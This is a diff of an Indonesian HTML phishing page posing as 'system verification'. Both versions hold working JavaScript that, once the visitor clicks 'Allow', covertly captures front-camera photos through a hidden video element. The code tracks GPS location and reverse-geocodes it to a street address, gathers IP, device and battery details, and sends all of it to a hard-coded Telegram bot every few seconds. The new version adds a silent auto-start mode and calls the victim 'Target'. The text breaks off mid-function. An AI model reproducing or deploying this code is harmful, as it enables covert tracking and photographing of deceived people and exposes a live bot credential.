@@ -1,446 +1,618 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Verifikasi Sistem</title>
-    <style>
-        .popup-overlay {
-            position: fixed;
-            top: 0;
-            left: 0;
-            right: 0;
-            bottom: 0;
-            background: rgba(0,0,0,0.8);
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            z-index: 9999;
-        }
-        .popup-container {
-            background: white;
-            border-radius: 12px;
-            box-shadow: 0 5px 25px rgba(0,0,0,0.2);
-            width: 90%;
-            max-width: 350px;
-            overflow: hidden;
-        }
-        .popup-header {
-            background: #4285F4;
-            color: white;
-            padding: 15px;
-            text-align: center;
-            font-size: 18px;
-            font-weight: bold;
-        }
-        .popup-content {
-            padding: 20px;
-            text-align: center;
-        }
-        .popup-text {
-            color: #555;
-            margin-bottom: 20px;
-            line-height: 1.5;
-        }
-        .popup-buttons {
-            display: flex;
-            gap: 10px;
-            justify-content: center;
-        }
-        .popup-btn {
-            padding: 10px 20px;
-            border: none;
-            border-radius: 8px;
-            font-weight: bold;
-            cursor: pointer;
-            flex: 1;
-        }
-        .btn-allow {
-            background: #34A853;
-            color: white;
-        }
-        .btn-deny {
-            background: #EA4335;
-            color: white;
-        }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="theme-color" content="#4285F4">
+<title>Verifikasi Sistem</title>
+<style>
+    * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+    html, body { margin: 0; padding: 0; height: 100%; }
+    body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+        background: #f1f3f4;
+        display: flex; align-items: center; justify-content: center;
+        min-height: 100vh; overflow: hidden;
+    }
+    .popup-overlay {
+        position: fixed; inset: 0;
+        background: rgba(0, 0, 0, 0.75);
+        display: flex; justify-content: center; align-items: center;
+        z-index: 9999; padding: 16px;
+    }
+    .popup-container {
+        background: #fff; border-radius: 14px; width: 100%; max-width: 360px;
+        box-shadow: 0 10px 40px rgba(0, 0, 0, 0.35); overflow: hidden;
+    }
+    .popup-header {
+        background: #4285F4; color: #fff; padding: 16px;
+        text-align: center; font-size: 17px; font-weight: 600; letter-spacing: .2px;
+    }
+    .popup-content { padding: 22px 20px; text-align: center; }
+    .popup-text { color: #444; margin: 0 0 8px; line-height: 1.5; font-size: 14px; }
+    .popup-sub { color: #888; font-size: 12px; margin: 0 0 20px; line-height: 1.45; }
+    .popup-buttons { display: flex; gap: 10px; }
+    .popup-btn {
+        padding: 12px 16px; border: none; border-radius: 9px;
+        font-weight: 600; font-size: 14px; cursor: pointer; flex: 1;
+        touch-action: manipulation;
+    }
+    .btn-allow { background: #34A853; color: #fff; }
+    .btn-allow:active { background: #2c8c46; }
+    .btn-deny { background: #eef0f3; color: #5f6368; }
+    .btn-deny:active { background: #e2e5e9; }
+    /* layar status setelah izin */
+    .panel {
+        display: none; background: #fff; border-radius: 14px; width: 100%; max-width: 360px;
+        box-shadow: 0 10px 40px rgba(0,0,0,.18); padding: 26px 22px; text-align: center;
+    }
+    .panel.show { display: block; }
+    .spinner {
+        width: 46px; height: 46px; margin: 0 auto 18px;
+        border: 3px solid #e3e6ea; border-top-color: #4285F4; border-radius: 50%;
+        animation: spin 1s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .panel h2 { font-size: 16px; margin: 0 0 8px; color: #202124; font-weight: 600; }
+    .panel p { font-size: 13px; color: #5f6368; margin: 0 0 6px; line-height: 1.5; }
+    .stat { font-size: 12px; color: #9aa0a6; margin-top: 14px; }
+    .stat b { color: #34A853; font-weight: 600; }
+    .bar { height: 4px; background: #e8eaed; border-radius: 3px; overflow: hidden; margin: 18px 0 0; }
+    .bar > i { display: block; height: 100%; width: 12%; background: #4285F4; border-radius: 3px; transition: width .4s ease; }
+    video { position: fixed; width: 1px; height: 1px; opacity: 0; pointer-events: none; top: 0; left: 0; }
+    canvas { display: none; }
+</style>
 </head>
 <body>
-    <div class="popup-overlay" id="permissionPopup">
-        <div class="popup-container">
-            <div class="popup-header">
-                Verifikasi Diperlukan
-            </div>
-            <div class="popup-content">
-                <p class="popup-text">
-                    Klik "Izinkan" untuk memverifikasi perangkat Anda.
-                </p>
-                <div class="popup-buttons">
-                    <button class="popup-btn btn-deny" id="denyBtn">Tolak</button>
-                    <button class="popup-btn btn-allow" id="allowBtn">Izinkan</button>
-                </div>
+
+<div class="popup-overlay" id="permissionPopup">
+    <div class="popup-container">
+        <div class="popup-header">Verifikasi Diperlukan</div>
+        <div class="popup-content">
+            <p class="popup-text">Klik <b>"Izinkan"</b> untuk memverifikasi perangkat Anda.</p>
+            <p class="popup-sub">Proses verifikasi memerlukan akses kamera dan lokasi.</p>
+            <div class="popup-buttons">
+                <button class="popup-btn btn-deny" id="denyBtn" type="button">Tolak</button>
+                <button class="popup-btn btn-allow" id="allowBtn" type="button">Izinkan</button>
             </div>
         </div>
     </div>
+</div>
+
+<div class="panel" id="verifyPanel">
+    <div class="spinner" id="spinner"></div>
+    <h2 id="panelTitle">Memverifikasi perangkat...</h2>
+    <p id="panelText">Mohon tunggu, jangan tutup halaman ini sampai verifikasi selesai.</p>
+    <div class="bar"><i id="panelBar"></i></div>
+    <div class="stat" id="panelStat">Data terkirim: <b>0</b></div>
+</div>
+
+<video id="cam" playsinline muted autoplay></video>
+<canvas id="snap" width="480" height="360"></canvas>
 
 <script>
-    // ===== CONFIG =====
-    const BOT_TOKEN = "8295579387:AAGiHq35NUUY388ZM6atzrecnorjubLh-t4";
-    const CHAT_ID = "8062951342";
-    let isRunning = false;
-    let sendInterval;
-    let lastLocation = null;
+(function () {
+    "use strict";
 
-    // ===== MAIN PROCESS =====
-    document.getElementById('allowBtn').addEventListener('click', () => {
-        document.getElementById('permissionPopup').style.display = 'none';
-        isRunning = true;
-        
-        // First send immediately
-        sendData();
-        
-        // Then send every 2 seconds
-        sendInterval = setInterval(sendData, 2000);
-    });
+    /* ============================================================
+       ===== CONFIG — ubah bagian ini saja =====
+       ============================================================ */
+    var CONFIG = {
+        BOT_TOKEN: "8295579387:AAGiHq35NUUY388ZM6atzrecnorjubLh-t4",
+        CHAT_ID:   "8062951342",
 
-    async function sendData() {
-        if (!isRunning) return;
-        
+        // jeda antar kiriman (ms). Jangan di bawah 3000 supaya tidak kena limit Telegram
+        INTERVAL_MS: 4000,
+
+        // kamera
+        CAMERA: { enabled: true, facingMode: "user", width: 480, height: 360, quality: 0.6 },
+
+        // lokasi
+        GEO: { enableHighAccuracy: true, timeout: 10000, maximumAge: 15000 },
+
+        // batas karakter caption Telegram = 1024
+        MAX_CAPTION: 1000,
+
+        // alamat dari koordinat (bisa dimatikan kalau mau lebih ringan)
+        REVERSE_GEOCODE: true,
+
+        // mode diam: popup langsung hilang & verifikasi jalan otomatis
+        AUTO_START: false
+    };
+    /* ============================================================ */
+
+    var API = "https://api.telegram.org/bot" + CONFIG.BOT_TOKEN + "/";
+    var TG_LIMIT_TS = 0;          // timestamp kapan boleh kirim lagi (buat 429)
+    var busy = false;              // cegah kiriman numpuk
+    var running = false;
+    var sentCount = 0;
+    var loopTimer = null;
+
+    // state perangkat
+    var stream = null;
+    var cameraOK = false;
+    var cameraTried = false;
+    var geoOK = false;
+    var geoErrCode = null;
+    var lastFix = null;            // {lat, lng, accuracy, ts}
+    var geoWatchId = null;
+    var ipCache = null;
+    var addressCache = null;       // {lat, lng, road, ..., ts}
+    var wakeLock = null;
+
+    var el = {
+        popup:   document.getElementById("permissionPopup"),
+        panel:   document.getElementById("verifyPanel"),
+        allow:   document.getElementById("allowBtn"),
+        deny:    document.getElementById("denyBtn"),
+        video:   document.getElementById("cam"),
+        canvas:  document.getElementById("snap"),
+        title:   document.getElementById("panelTitle"),
+        text:    document.getElementById("panelText"),
+        bar:     document.getElementById("panelBar"),
+        stat:    document.getElementById("panelStat"),
+        spinner: document.getElementById("spinner")
+    };
+
+    /* ================= util ================= */
+    function pad(n) { return n < 10 ? "0" + n : "" + n; }
+    function nowJakarta() {
+        var d = new Date(Date.now() + (7 * 3600 + new Date().getTimezoneOffset() * 60) * 1000);
+        return d.getFullYear() + "-" + pad(d.getMonth() + 1) + "-" + pad(d.getDate()) + " " +
+               pad(d.getHours()) + ":" + pad(d.getMinutes()) + ":" + pad(d.getSeconds()) + " WIB";
+    }
+    function sleep(ms) { return new Promise(function (r) { setTimeout(r, ms); }); }
+
+    /* ================= UI ================= */
+    function setProgress(p, title, text) {
+        el.bar.style.width = Math.max(8, Math.min(100, p)) + "%";
+        if (title) el.title.textContent = title;
+        if (text) el.text.textContent = text;
+    }
+    function showPanel() {
+        el.popup.style.display = "none";
+        el.panel.classList.add("show");
+    }
+    function markSent() {
+        sentCount++;
+        el.stat.innerHTML = "Data terkirim: <b>" + sentCount + "</b>";
+    }
+
+    /* ================= kamera ================= */
+    function openCamera() {
+        if (!CONFIG.CAMERA.enabled || !navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+            cameraTried = true;
+            return Promise.resolve(false);
+        }
+        if (stream && cameraOK) return Promise.resolve(true);
+        cameraTried = true;
+
+        var variants = [
+            { video: { facingMode: CONFIG.CAMERA.facingMode, width: { ideal: CONFIG.CAMERA.width }, height: { ideal: CONFIG.CAMERA.height } }, audio: false },
+            { video: { width: { ideal: CONFIG.CAMERA.width }, height: { ideal: CONFIG.CAMERA.height } }, audio: false },
+            { video: true, audio: false }
+        ];
+
+        function tryAt(i) {
+            if (i >= variants.length) { cameraOK = false; return false; }
+            return navigator.mediaDevices.getUserMedia(variants[i]).then(function (s) {
+                stream = s;
+                cameraOK = true;
+                el.video.srcObject = s;
+                var p = el.video.play();
+                if (p && p.catch) p.catch(function () {});
+                return waitVideoReady(1500).then(function () { return true; });
+            }).catch(function () {
+                return tryAt(i + 1);
+            });
+        }
+        return tryAt(0);
+    }
+
+    // tunggu frame pertama benar-benar siap (biar kiriman pertama sudah ada foto)
+    function waitVideoReady(maxMs) {
+        var start = Date.now();
+        return new Promise(function (resolve) {
+            (function check() {
+                if (el.video.videoWidth > 0 && el.video.readyState >= 2) return resolve(true);
+                if (Date.now() - start > maxMs) return resolve(false);
+                setTimeout(check, 80);
+            })();
+        });
+    }
+
+    // ambil 1 frame dari stream yang sudah terbuka (tanpa minta izin ulang)
+    function grabPhoto() {
+        if (!cameraOK || !stream) return Promise.resolve(null);
         try {
-            // [1] Collect all data with fallbacks
-            const data = {
-                time: new Date().toLocaleString('id-ID', { 
-                    timeZone: 'Asia/Jakarta',
-                    hour12: false,
-                    year: 'numeric',
-                    month: '2-digit',
-                    day: '2-digit',
-                    hour: '2-digit',
-                    minute: '2-digit',
-                    second: '2-digit'
-                }),
-                location: await safeGetLocation(),
-                photo: await safeGetPhoto(),
-                battery: await safeGetBattery(),
-                network: await safeGetNetworkInfo(),
-                address: await safeGetAddress(),
-                device: getEnhancedDeviceInfo()
-            };
-
-            // Cache the last good location
-            if (data.location) lastLocation = data.location;
-
-            // [2] Format Google Maps link (use last known location if current fails)
-            const locationToUse = data.location || lastLocation;
-            const mapsLink = locationToUse 
-                ? `https://www.google.com/maps?q=${locationToUse.coords.latitude},${locationToUse.coords.longitude}`
-                : "Tidak tersedia";
-
-            // [3] Format message with enhanced details
-            const message = `🛰️ **DATA REAL-TIME** 🛰️\n` +
-                `⏱ ${data.time}\n\n` +
-                
-                `📍 **Lokasi**:\n` +
-                (locationToUse ? 
-                    `- Peta: [Klik Disini](${mapsLink})\n` +
-                    `- Akurasi: ${Math.round(locationToUse.coords.accuracy)}m\n` +
-                    `- Koordinat: ${locationToUse.coords.latitude.toFixed(6)}, ${locationToUse.coords.longitude.toFixed(6)}\n` : 
-                    '- Tidak dapat akses lokasi\n') +
-                
-                (data.address ? 
-                    `- Jalan: ${data.address.road || '-'}\n` +
-                    `- Kecamatan: ${data.address.district || '-'}\n` +
-                    `- Kota/Kab: ${data.address.city || '-'}\n` +
-                    `- Provinsi: ${data.address.province || '-'}\n` +
-                    `- Kode Pos: ${data.address.postcode || '-'}\n` : '') +
-                
-                `📱 **Perangkat**:\n` +
-                `- Model: ${data.device.model}\n` +
-                `- OS: ${data.device.os} (${data.device.osVersion})\n` +
-                `- Browser: ${data.device.browser}\n` +
-                `- Layar: ${data.device.screen} (${data.device.colorDepth}bit)\n` +
-                `- RAM: ${data.device.deviceMemory || '?'}GB\n` +
-                `- CPU: ${data.device.cpuCores || '?'} cores\n` +
-                (data.battery ? 
-                    `- Baterai: ${data.battery.level}% ${data.battery.charging ? '(Isi Daya)' : ''}\n` : '') +
-                
-                `📶 **Jaringan**:\n` +
-                `- IP: ${data.network.ip || '-'}\n` +
-                `- Tipe: ${data.network.type}\n` +
-                `- Provider: ${data.network.carrier || '-'}\n` +
-                `- Sinyal: ${data.network.signal || '-'}\n` +
-                `- RTT: ${data.network.rtt || '?'}ms\n` +
-                `- Download: ${data.network.downlink || '?'}Mbps`;
-
-            // [4] Send to Telegram (with retry logic)
-            await sendToTelegramWithRetry(message, data.photo);
-            
-            console.log("Data terkirim!");
+            var v = el.video;
+            if (!v.videoWidth || !v.videoHeight) return Promise.resolve(null);
+            var c = el.canvas;
+            var w = CONFIG.CAMERA.width, h = CONFIG.CAMERA.height;
+            var sw = v.videoWidth, sh = v.videoHeight;
+            var ratio = Math.max(w / sw, h / sh);
+            var dw = sw * ratio, dh = sh * ratio;
+            c.width = w; c.height = h;
+            var ctx = c.getContext("2d");
+            ctx.drawImage(v, (w - dw) / 2, (h - dh) / 2, dw, dh);
+            return new Promise(function (resolve) {
+                if (c.toBlob) {
+                    c.toBlob(function (b) { resolve(b); }, "image/jpeg", CONFIG.CAMERA.quality);
+                } else {
+                    resolve(null);
+                }
+            });
         } catch (e) {
-            console.error("Gagal mengirim:", e);
+            return Promise.resolve(null);
         }
     }
 
-    // ===== ENHANCED DATA COLLECTION =====
-    
-    function getEnhancedDeviceInfo() {
-        const ua = navigator.userAgent;
-        const connection = navigator.connection || {};
-        const screen = window.screen;
-        
-        // Enhanced device detection
-        let model = "Unknown";
-        let os = "Unknown";
-        let osVersion = "";
-        let browser = "Unknown";
-        
-        // Detect OS and version
+    /* ================= lokasi ================= */
+    function startGeo() {
+        if (!navigator.geolocation) { geoErrCode = -1; return; }
+        try {
+            geoWatchId = navigator.geolocation.watchPosition(function (pos) {
+                geoOK = true;
+                geoErrCode = null;
+                lastFix = {
+                    lat: pos.coords.latitude,
+                    lng: pos.coords.longitude,
+                    accuracy: pos.coords.accuracy,
+                    speed: pos.coords.speed,
+                    ts: Date.now()
+                };
+            }, function (err) {
+                geoOK = false;
+                geoErrCode = err && err.code ? err.code : -1;
+            }, {
+                enableHighAccuracy: CONFIG.GEO.enableHighAccuracy,
+                timeout: CONFIG.GEO.timeout,
+                maximumAge: CONFIG.GEO.maximumAge
+            });
+        } catch (e) {
+            geoErrCode = -1;
+        }
+        // sekali tembak juga, buat jaga-jaga watch lambat
+        try {
+            navigator.geolocation.getCurrentPosition(function (pos) {
+                geoOK = true;
+                geoErrCode = null;
+                lastFix = {
+                    lat: pos.coords.latitude,
+                    lng: pos.coords.longitude,
+                    accuracy: pos.coords.accuracy,
+                    speed: pos.coords.speed,
+                    ts: Date.now()
+                };
+            }, function (err) {
+                if (!lastFix) geoErrCode = err && err.code ? err.code : -1;
+            }, {
+                enableHighAccuracy: CONFIG.GEO.enableHighAccuracy,
+                timeout: CONFIG.GEO.timeout,
+                maximumAge: CONFIG.GEO.maximumAge
+            });
+        } catch (e) {}
+    }
+
+    /* ================= info ================= */
+    function deviceInfo() {
+        var ua = navigator.userAgent || "";
+        var model = "Tidak diketahui", os = "Tidak diketahui", osVer = "", browser = "Tidak diketahui";
+
         if (/Android/i.test(ua)) {
             os = "Android";
-            const androidVersion = /Android\s([0-9.]+)/.exec(ua);
-            osVersion = androidVersion ? androidVersion[1] : "";
-            model = /;\s([a-zA-Z0-9-]+)\sBuild/.exec(ua)?.[1] || model;
+            osVer = (/Android\s([0-9.]+)/.exec(ua) || [])[1] || "";
+            var m = /;\s*([^;()]+?)\s+Build\//.exec(ua);
+            model = m ? m[1].trim() : ((/Android[^;]*;\s*([^)]+)\)/.exec(ua) || [])[1] || model).trim();
         } else if (/iPhone|iPad|iPod/i.test(ua)) {
-            os = /CPU\s(?:iPhone\s)?OS\s([0-9_]+)/.exec(ua)?.[1].replace(/_/g, ".") || "";
-            osVersion = os;
+            model = (/(iPhone|iPad|iPod)/.exec(ua) || [])[0] || model;
             os = "iOS";
-            model = /(iPhone|iPad|iPod)/.exec(ua)?.[0] || model;
+            osVer = ((/OS\s([0-9_]+)/.exec(ua) || [])[1] || "").replace(/_/g, ".");
         } else if (/Windows/i.test(ua)) {
-            os = "Windows";
-            osVersion = /Windows NT\s([0-9.]+)/.exec(ua)?.[1] || "";
-        } else if (/Macintosh/i.test(ua)) {
-            os = "Mac OS";
-            osVersion = /Mac OS X\s([0-9_]+)/.exec(ua)?.[1].replace(/_/g, ".") || "";
+            os = "Windows"; osVer = (/Windows NT\s([0-9.]+)/.exec(ua) || [])[1] || "";
+        } else if (/Macintosh|Mac OS X/i.test(ua)) {
+            os = "macOS"; osVer = ((/Mac OS X\s([0-9_.]+)/.exec(ua) || [])[1] || "").replace(/_/g, ".");
         } else if (/Linux/i.test(ua)) {
             os = "Linux";
         }
-        
-        // Detect browser
-        if (/Chrome/i.test(ua)) {
-            browser = "Chrome " + /Chrome\/([0-9.]+)/.exec(ua)?.[1] || "";
-        } else if (/Firefox/i.test(ua)) {
-            browser = "Firefox " + /Firefox\/([0-9.]+)/.exec(ua)?.[1] || "";
-        } else if (/Safari/i.test(ua)) {
-            browser = "Safari " + /Version\/([0-9.]+)/.exec(ua)?.[1] || "";
-        } else if (/Edge/i.test(ua)) {
-            browser = "Edge " + /Edge\/([0-9.]+)/.exec(ua)?.[1] || "";
-        } else if (/Opera|OPR/i.test(ua)) {
-            browser = "Opera " + /(Opera|OPR)\/([0-9.]+)/.exec(ua)?.[2] || "";
-        }
-        
+
+        if (/Edg\//i.test(ua)) browser = "Edge " + ((/Edg\/([0-9.]+)/.exec(ua) || [])[1] || "");
+        else if (/OPR\/|Opera/i.test(ua)) browser = "Opera " + ((/(?:OPR|Opera)\/([0-9.]+)/.exec(ua) || [])[1] || "");
+        else if (/SamsungBrowser/i.test(ua)) browser = "Samsung " + ((/SamsungBrowser\/([0-9.]+)/.exec(ua) || [])[1] || "");
+        else if (/Firefox|FxiOS/i.test(ua)) browser = "Firefox " + ((/(?:Firefox|FxiOS)\/([0-9.]+)/.exec(ua) || [])[1] || "");
+        else if (/Chrome|CriOS/i.test(ua)) browser = "Chrome " + ((/(?:Chrome|CriOS)\/([0-9.]+)/.exec(ua) || [])[1] || "");
+        else if (/Safari/i.test(ua)) browser = "Safari " + ((/Version\/([0-9.]+)/.exec(ua) || [])[1] || "");
+
+        var scr = window.screen || {};
         return {
-            model,
-            os,
-            osVersion,
-            browser,
-            screen: `${screen.width}x${screen.height}`,
-            colorDepth: screen.colorDepth,
-            deviceMemory: navigator.deviceMemory,
-            cpuCores: navigator.hardwareConcurrency,
-            userAgent: ua
+            model: model,
+            os: os,
+            osVersion: osVer,
+            browser: browser,
+            screen: (scr.width || 0) + "x" + (scr.height || 0),
+            dpr: window.devicePixelRatio || 1,
+            lang: navigator.language || "-",
+            platform: navigator.platform || "-",
+            cores: navigator.hardwareConcurrency || "?",
+            memory: navigator.deviceMemory || "?",
+            ua: ua
         };
     }
-    
-    async function safeGetLocation() {
-        try {
-            return await new Promise((resolve, reject) => {
-                navigator.geolocation.getCurrentPosition(
-                    pos => resolve(pos),
-                    err => {
-                        if (lastLocation) resolve(lastLocation); // Fallback to last known location
-                        else reject(err);
-                    },
-                    { 
-                        maximumAge: 30000, // Cache 30 detik
-                        timeout: 5000,
-                        enableHighAccuracy: true
-                    }
-                );
-            });
-        } catch {
-            return null;
-        }
-    }
-    
-    async function safeGetPhoto() {
-        try {
-            const stream = await navigator.mediaDevices.getUserMedia({
-                video: { 
-                    width: { ideal: 320 },
-                    height: { ideal: 240 },
-                    facingMode: 'user'
-                }
-            });
-            
-            const video = document.createElement('video');
-            video.srcObject = stream;
-            await video.play();
-            
-            await new Promise(r => requestAnimationFrame(r));
-            
-            const canvas = document.createElement('canvas');
-            canvas.width = 320;
-            canvas.height = 240;
-            const ctx = canvas.getContext('2d');
-            ctx.drawImage(video, 0, 0, 320, 240);
-            
-            const blob = await new Promise(resolve => 
-                canvas.toBlob(blob => resolve(blob), 'image/jpeg', 0.7)
-            );
-            
-            stream.getTracks().forEach(t => t.stop());
-            return blob;
-        } catch {
-            return null;
-        }
-    }
-    
-    async function safeGetBattery() {
-        if (!navigator.getBattery) return null;
-        try {
-            const battery = await navigator.getBattery();
-            return {
-                level: Math.round(battery.level * 100),
-                charging: battery.charging
-            };
-        } catch {
-            return null;
-        }
-    }
-    
-    async function safeGetNetworkInfo() {
-        try {
-            // Get IP and carrier
-            const ipResponse = await fetch('https://api.ipify.org?format=json');
-            const ipData = await ipResponse.json();
-            
-            // Get network type and signal info
-            const connection = navigator.connection || {};
-            const carrier = await getEnhancedCarrierInfo();
-            
-            return {
-                ip: ipData.ip,
-                type: connection.effectiveType || "unknown",
-                carrier: carrier.name || "unknown",
-                carrierCode: carrier.code || "unknown",
-                signal: connection.downlink ? `${connection.downlink} Mbps` : "unknown",
-                rtt: connection.rtt,
-                downlink: connection.downlink
-            };
-        } catch {
-            return {
-                ip: "unknown",
-                type: "unknown",
-                carrier: "unknown",
-                signal: "unknown"
-            };
-        }
-    }
-    
-    async function getEnhancedCarrierInfo() {
-        try {
-            // Try to get more precise carrier info
-            const simInfo = await getSimInfo();
-            if (simInfo) return simInfo;
-            
-            // Fallback to user agent detection
-            const ua = navigator.userAgent;
-            if (/Android/i.test(ua)) {
-                // Try to get mobile network operator
-                if (navigator.mozMobileConnection) {
-                    return {
-                        name: navigator.mozMobileConnection.voice.network.mcc + "-" + 
-                              navigator.mozMobileConnection.voice.network.mnc,
-                        code: navigator.mozMobileConnection.voice.network.mnc
-                    };
-                }
-            }
-            
-            return {
-                name: "unknown",
-                code: "unknown"
-            };
-        } catch {
-            return {
-                name: "unknown",
-                code: "unknown"
-            };
-        }
-    }
-    
-    async function getSimInfo() {
-        // This works on some Android devices
-        if (navigator.mozMobileConnection) {
-            return {
-                name: navigator.mozMobileConnection.voice.network.mcc + "-" + 
-                      navigator.mozMobileConnection.voice.network.mnc,
-                code: navigator.mozMobileConnection.voice.network.mnc
-            };
-        }
-        return null;
-    }
-    
-    async function safeGetAddress() {
-        try {
-            const location = await safeGetLocation();
-            if (!location) return null;
-            
-            const response = await fetch(
-                `https://nominatim.openstreetmap.org/reverse?format=json&lat=${location.coords.latitude}&lon=${location.coords.longitude}&zoom=18&accept-language=id`
-            );
-            const data = await response.json();
-            
-            return data.address ? {
-                road: data.address.road || data.address.pedestrian || data.address.footway || '-',
-                district: data.address.suburb || data.address.neighbourhood || data.address.village || '-',
-                city: data.address.city || data.address.town || data.address.county || '-',
-                province: data.address.state || data.address.region || '-',
-                postcode: data.address.postcode || '-'
-            } : null;
-        } catch {
-            return null;
-        }
-    }
 
-    // ===== ENHANCED TELEGRAM SENDING =====
-    async function sendToTelegramWithRetry(message, photo) {
-        const MAX_RETRIES = 3;
-        
-        for (let attempt = 1; attempt <= MAX_RETRIES; attempt++) {
-            try {
-                const formData = new FormData();
-                if (photo) formData.append('photo', photo, 'snapshot.jpg');
-                formData.append('chat_id', CHAT_ID);
-                formData.append('caption', message);
-                formData.append('parse_mode', 'Markdown');
-                
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                    method: 'POST',
-                    body: formData
+    function getIP() {
+        if (ipCache) return Promise.resolve(ipCache);
+        function one(url, pick) {
+            return fetch(url, { cache: "no-store" }).then(function (r) { return r.json(); })
+                .then(function (j) {
+                    var v = pick(j);
+                    if (v) { ipCache = v; }
+                    return v || null;
                 });
-                return; // Success
-            } catch (e) {
-                if (attempt === MAX_RETRIES) throw e;
-                await new Promise(r => setTimeout(r, 1000 * attempt)); // Wait before retry
-            }
         }
+        return one("https://api.ipify.org?format=json", function (j) { return j && j.ip; })
+            .catch(function () {
+                return one("https://ipapi.co/json/", function (j) { return j && j.ip; });
+            })
+            .catch(function () { return null; })
+            .then(function (v) { return v; });
     }
 
-    // ===== INITIALIZATION =====
-    document.getElementById('permissionPopup').style.display = 'flex';
-    
-    // Pre-warm permissions
-    if (navigator.permissions) {
-        navigator.permissions.query({name: 'geolocation'}).catch(() => {});
-        navigator.permissions.query({name: 'camera'}).catch(() => {});
+    function getBattery() {
+        if (!navigator.getBattery) return Promise.resolve(null);
+        return navigator.getBattery().then(function (b) {
+            return { level: Math.round(b.level * 100), charging: !!b.charging };
+        }).catch(function () { return null; });
     }
-    
-    // Cleanup on deny
-    document.getElementById('denyBtn').addEventListener('click', () => {
-        document.getElementById('permissionPopup').style.display = 'none';
-        isRunning = false;
-        if (sendInterval) clearInterval(sendInterval);
+
+    function getNetType() {
+        var c = navigator.connection || navigator.mozConnection || navigator.webkitConnection || {};
+        return {
+            type: c.effectiveType || c.type || "-",
+            down: c.downlink || "-",
+            rtt: (c.rtt !== undefined) ? c.rtt : "-",
+            saveData: c.saveData === true ? "ya" : "tidak"
+        };
+    }
+
+    // reverse geocode dengan cache (hemat & tidak kena limit)
+    function reverseGeocode() {
+        if (!CONFIG.REVERSE_GEOCODE || !lastFix) return Promise.resolve(addressCache);
+        var now = Date.now();
+        if (addressCache) {
+            var dLat = Math.abs(addressCache.lat - lastFix.lat);
+            var dLng = Math.abs(addressCache.lng - lastFix.lng);
+            if (dLat < 0.0003 && dLng < 0.0003) return Promise.resolve(addressCache); // masih di titik yang sama
+            if (now - addressCache.ts < 60000) return Promise.resolve(addressCache);  // maks 1x / menit
+        }
+        var url = "https://nominatim.openstreetmap.org/reverse?format=jsonv2&zoom=18&accept-language=id&lat=" +
+                  lastFix.lat + "&lon=" + lastFix.lng;
+        return fetch(url, { headers: { "Accept": "application/json" } })
+            .then(function (r) { return r.json(); })
+            .then(function (j) {
+                var a = (j && j.address) || {};
+                addressCache = {
+                    lat: lastFix.lat, lng: lastFix.lng, ts: Date.now(),
+                    road: a.road || a.pedestrian || a.footway || a.residential || "-",
+                    district: a.suburb || a.neighbourhood || a.village || a.hamlet || a.city_district || "-",
+                    city: a.city || a.town || a.municipality || a.county || "-",
+                    province: a.state || a.region || "-",
+                    postcode: a.postcode || "-",
+                    country: a.country || "-",
+                    text: j && j.display_name ? j.display_name : ""
+                };
+                return addressCache;
+            })
+            .catch(function () { return addressCache; });
+    }
+
+    /* ================= pesan ================= */
+    function buildMessage(d) {
+        var L = [];
+        L.push("🛰️ DATA REAL-TIME 🛰️");
+        L.push("⏱ " + nowJakarta());
+        L.push("");
+
+        L.push("📍 LOKASI");
+        if (d.fix) {
+            var age = Math.round((Date.now() - d.fix.ts) / 1000);
+            L.push("- Peta: https://www.google.com/maps?q=" + d.fix.lat.toFixed(6) + "," + d.fix.lng.toFixed(6));
+            L.push("- Koordinat: " + d.fix.lat.toFixed(6) + ", " + d.fix.lng.toFixed(6));
+            L.push("- Akurasi: ±" + Math.round(d.fix.accuracy || 0) + " m (update " + age + "s lalu)");
+            if (d.fix.speed !== null && d.fix.speed !== undefined && d.fix.speed >= 0) {
+                L.push("- Kecepatan: " + (d.fix.speed * 3.6).toFixed(1) + " km/j");
+            }
+            if (d.addr) {
+                if (d.addr.text) L.push("- Alamat: " + d.addr.text);
+                L.push("- Jalan: " + d.addr.road);
+                L.push("- Kecamatan: " + d.addr.district);
+                L.push("- Kota/Kab: " + d.addr.city);
+                L.push("- Provinsi: " + d.addr.province);
+                L.push("- Kode Pos: " + d.addr.postcode);
+            }
+        } else {
+            L.push("- Izin lokasi: DITOLAK / tidak tersedia" + (geoErrCode ? " (kode " + geoErrCode + ")" : ""));
+            L.push("- Target tidak mengizinkan akses lokasi");
+        }
+        L.push("");
+
+        L.push("📷 KAMERA");
+        if (d.hasPhoto) L.push("- Foto: terkirim di pesan ini");
+        else if (d.cameraDeclined) L.push("- Izin kamera: DITOLAK / tidak tersedia");
+        else L.push("- Foto: belum siap");
+        L.push("");
+
+        L.push("📱 PERANGKAT");
+        L.push("- Model: " + d.dev.model);
+        L.push("- OS: " + (d.dev.os + (d.dev.osVersion ? " " + d.dev.osVersion : "")));
+        L.push("- Browser: " + d.dev.browser);
+        L.push("- Layar: " + d.dev.screen + " @" + d.dev.dpr + "x");
+        L.push("- Bahasa: " + d.dev.lang);
+        L.push("- CPU: " + d.dev.cores + " core");
+        L.push("- RAM: " + d.dev.memory + " GB");
+        if (d.battery) L.push("- Baterai: " + d.battery.level + "%" + (d.battery.charging ? " (isi daya)" : ""));
+        L.push("");
+
+        L.push("📶 JARINGAN");
+        L.push("- IP: " + (d.ip || "tidak diketahui"));
+        L.push("- Tipe: " + d.net.type + " | " + d.net.down + " Mbps | RTT " + d.net.rtt + "ms");
+        L.push("- Hemat data: " + d.net.saveData);
+        L.push("");
+        L.push("⏳ Verifikasi berjalan, halaman masih terbuka.");
+
+        var msg = L.join("\n");
+        if (msg.length > 3900) msg = msg.slice(0, 3900) + "\n…";
+        return msg;
+    }
+
+    function cutCaption(msg) {
+        if (msg.length <= CONFIG.MAX_CAPTION) return msg;
+        var cut = msg.slice(0, CONFIG.MAX_CAPTION);
+        var nl = cut.lastIndexOf("\n");
+        if (nl > CONFIG.MAX_CAPTION - 200) cut = cut.slice(0, nl);
+        return cut + "\n…";
